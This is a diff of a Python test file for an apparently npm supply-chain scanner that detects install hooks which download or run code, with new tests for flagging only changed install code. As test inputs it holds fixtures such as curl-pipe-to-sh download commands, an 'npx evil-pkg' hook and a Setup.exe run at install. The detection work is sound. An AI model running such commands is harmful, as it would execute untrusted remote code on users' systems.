@@ -8,6 +8,7 @@ import pytest
 from kitsunox.core.models import PackageVersionRef, PublishInfo, Severity, VersionSnapshot
 from kitsunox.ecosystems.npm.install import inline_blanked, install_sources
 from kitsunox.ecosystems.npm.rules.install_download import (
+    TEXT,
     InstallDownload,
     download_source,
     downloads,
@@ -130,7 +131,7 @@ def test_download_urls_in_install_code() -> None:
 
 
 def test_a_downloader_with_a_host_built_at_run_time() -> None:
-    """`msedgedriver@156.0.0` (unwanted) names only its CDN's root; `onpod` builds its URL."""
+    """`msedgedriver@156.0.0` names only its CDN's root; `onpod` builds its URL."""
     code = (
         b'const https = require("https"), fs = require("fs");\n'
         b"https.get(base + file, (res) => res.pipe(fs.createWriteStream(dest)));\n"
@@ -162,7 +163,7 @@ def test_hook_messages_and_fallbacks() -> None:
 
 def test_tools_that_fetch_third_party_code() -> None:
     """`playwright install chromium` started by the package's own hook (`phloem-ai`,
-    `autorunqa-runner`, unwanted), `pip install`, `npx skills add` (`boost-uxdesign`)."""
+    `autorunqa-runner`), `pip install`, `npx skills add` (`boost-uxdesign`)."""
     deps = {"dependencies": {"playwright": "^1"}}
     assert hook_forms("playwright install chromium", deps) == ["tool"]
     assert hook_forms("npx playwright install chromium", deps) == ["tool"]
@@ -181,8 +182,8 @@ def test_tools_that_fetch_third_party_code() -> None:
 
 def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     """v2 (round 8 R): Protractor's `webdriver-manager update` downloads geckodriver,
-    chromedriver and the Selenium server at install (`@percy/protractor@2.0.4-beta.0`,
-    unwanted). Naming it, or another `webdriver-manager` command, is not a download."""
+    chromedriver and the Selenium server at install (`@percy/protractor@2.0.4-beta.0`).
+    Naming it, or another `webdriver-manager` command, is not a download."""
     hook = "webdriver-manager update --no-chrome --no-standalone"
     assert hook_forms(hook) == ["tool"]
     assert hook_forms("npx webdriver-manager update") == ["npx", "tool"]
@@ -192,8 +193,8 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms("webdriver-manager status") == []
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
-    (finding,) = RULE.evaluate_code(hooked({}, hook=hook, base=True))
-    assert finding.rule_version == 6
+    (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
+    assert finding.rule_version == 7
     assert "browser drivers" in finding.explanation
 
 
@@ -211,14 +212,14 @@ def test_npx_of_a_package_that_is_not_a_dependency() -> None:
 
 
 def test_package_manager_guard_is_its_own_form() -> None:
-    """`npx only-allow pnpm` (`vite-plugin-console-banner@0.1.2`, unwanted): its own form, so
+    """`npx only-allow pnpm` (`vite-plugin-console-banner@0.1.2`): its own form, so
     the owner can drop it (`GUARDS_COUNT`)."""
     assert hook_forms("npx only-allow pnpm") == ["guard"]
     assert hook_forms("npx -y only-allow npm") == ["guard"]
 
 
 def test_npm_install_of_packages_that_are_not_dependencies() -> None:
-    """`98router@0.5.112` (unwanted) npm-installs `sql.js` into its own runtime directory."""
+    """`98router@0.5.112` npm-installs `sql.js` into its own runtime directory."""
     code = b'execSync("npm install sql.js better-sqlite3 --prefix " + dir)\n'
     assert forms(code) == ["npm"]
     deps = {"dependencies": {"sql.js": "^1", "better-sqlite3": "^9"}}
@@ -236,9 +237,9 @@ def test_handed_to_runner() -> None:
 
 
 def test_windows_executables_run_at_install() -> None:
-    """Decision 0015 (2026-11-10): an install hook that runs a Windows executable is unwanted at
-    best (`@pro-gram/drumbuddy`'s bundled `DrumBuddy-Setup.exe`, `rvm-windows`'s
-    `Start-Process` of its setup); the shells that run install code are not."""
+    """An install hook that runs a Windows executable (`@pro-gram/drumbuddy`'s bundled
+    `DrumBuddy-Setup.exe`, `rvm-windows`'s `Start-Process` of its setup); the shells that run
+    install code are not."""
     js = b"const installer = path.resolve(__dirname, 'payload', 'Setup.exe');\n"
     assert forms(js + b"execFileSync(installer, ['--update-app']);\n") == ["exe"]
     assert forms(js + b"console.log(installer);\n") == []
@@ -275,7 +276,7 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 6
+    assert finding.rule_version == 7
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -355,7 +356,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 6
+    assert finding.rule_version == 7
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -374,7 +375,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 6
+    assert finding.rule_version == 7
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -390,9 +391,100 @@ def test_the_rule_reports_with_evidence_changed_or_not() -> None:
     assert [(e.path, e.line_start) for e in finding.evidence] == [("setup.js", 1)]
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[fetch] ")
-    # Unchanged install code counts too (`ONLY_WHEN_CHANGED` is off under the strict ruling).
-    assert RULE.evaluate_code(hooked({"setup.js": code}, base=True, manifest=OWN)) != ()
+    assert finding.explanation.startswith(TEXT)
+    assert "unwanted" not in finding.explanation and "0015" not in finding.explanation
+    # v7 (W11): install code that is the previous release's gives nothing.
+    assert RULE.evaluate_code(hooked({"setup.js": code}, base=True, manifest=OWN)) == ()
     own = code.replace(b"mutagen-io/mutagen", b"kxorg/kx")
     (finding,) = RULE.evaluate_code(hooked({"setup.js": own}, manifest=OWN))
     assert "own host" in finding.explanation
     assert RULE.evaluate_code(hooked({"setup.js": b"run()\n"}, manifest=OWN)) == ()
+
+
+# v7 (step 4 W11, decision 0035): only new or changed install code.
+
+
+def update(
+    files: dict[str, bytes],
+    hook: str,
+    base_files: dict[str, bytes] | None,
+    base_hook: str = "",
+    *,
+    registry: dict[str, str] | None = None,
+    previous: str | None = "1.0.0",
+) -> CodeChange:
+    """Version 1.0.1 of `kx` (hook `hook`) against 1.0.0 (`base_files`, hook `base_hook`;
+    None: the previous release's files were not read). `registry`: the registry's scripts for
+    1.0.1 when they differ from the tarball's."""
+    meta = {**OWN, "scripts": {"postinstall": hook}}
+    tree = {"package.json": json.dumps(meta).encode(), **files}
+    base_tree = None
+    if base_files is not None:
+        base_meta = {**OWN, "scripts": {"postinstall": base_hook or hook}}
+        base_tree = {"package.json": json.dumps(base_meta).encode(), **base_files}
+    snap = VersionSnapshot(
+        ref=PackageVersionRef(ecosystem="npm", name="kx", version="1.0.1"),
+        publish=PublishInfo(),
+        manifest={**meta, "scripts": registry} if registry is not None else meta,
+    )
+    return code_change(snap, tree, base_tree, CACHE, install_sources, previous)
+
+
+def test_an_unchanged_only_allow_hook_gives_nothing() -> None:
+    change = update({}, "npx only-allow pnpm", {})
+    assert change.install_unchanged is True
+    assert RULE.evaluate_code(change) == ()
+    # The same hook on a new package is read as before (`guard`).
+    (finding,) = RULE.evaluate_code(update({}, "npx only-allow pnpm", None, previous=None))
+    assert finding.evidence[0].snippet is not None
+    assert finding.evidence[0].snippet.startswith("[guard] ")
+    assert "A new package" in finding.explanation
+
+
+def test_a_hook_command_that_changes_gives_a_finding() -> None:
+    """The same files, but the hook's command line changed: v1-v6's file-only comparison
+    (`ONLY_WHEN_CHANGED`, now deleted) would have read this as unchanged."""
+    same = {"setup.js": b"run()\n"}
+    change = update(same, "npx evil-pkg", same, "npx only-allow pnpm")
+    assert change.install_unchanged is False
+    assert change.install_files == change.install_files_before
+    (finding,) = RULE.evaluate_code(change)
+    assert finding.rule_version == 7
+    assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
+    assert finding.evidence[0].snippet is not None
+    assert finding.evidence[0].snippet.startswith("[npx] ")
+    assert "evil-pkg" in finding.evidence[0].snippet
+    assert "no longer runs exactly what 1.0.0 ran" in finding.explanation
+
+
+def test_a_changed_install_file_gives_a_finding() -> None:
+    fetch = b'require("child_process").execSync("curl -fsSL https://dl.other.example/x.sh | sh")\n'
+    change = update({"setup.js": fetch}, "node setup.js", {"setup.js": b"run()\n"})
+    assert change.install_unchanged is False
+    (finding,) = RULE.evaluate_code(change)
+    assert finding.evidence[0].snippet is not None
+    assert finding.evidence[0].snippet.startswith("[fetch] ")
+    # Unchanged, the same download gives nothing; with the base unread, a finding.
+    assert (
+        RULE.evaluate_code(update({"setup.js": fetch}, "node setup.js", {"setup.js": fetch})) == ()
+    )
+    (unread,) = RULE.evaluate_code(update({"setup.js": fetch}, "node setup.js", None))
+    assert "could not be compared with 1.0.0's" in unread.explanation
+
+
+def test_no_base_gives_a_finding() -> None:
+    """An update whose previous release's files weren't read (None) counts as changed."""
+    change = update({}, "npx only-allow pnpm", None)
+    assert change.install_unchanged is None and change.previous_version == "1.0.0"
+    (finding,) = RULE.evaluate_code(change)
+    assert "could not be compared" in finding.explanation
+
+
+def test_a_registry_hook_that_differs_gives_a_finding() -> None:
+    """The tarball's hook and files are the previous release's, but the registry's metadata
+    (what npm runs) adds a download: install code changed."""
+    registry = {"postinstall": "npx only-allow pnpm", "preinstall": "npx evil-pkg"}
+    change = update({}, "npx only-allow pnpm", {}, registry=registry)
+    assert change.install_unchanged is False
+    (finding,) = RULE.evaluate_code(change)
+    assert {e.snippet.split("]")[0] for e in finding.evidence if e.snippet} == {"[npx", "[guard"}
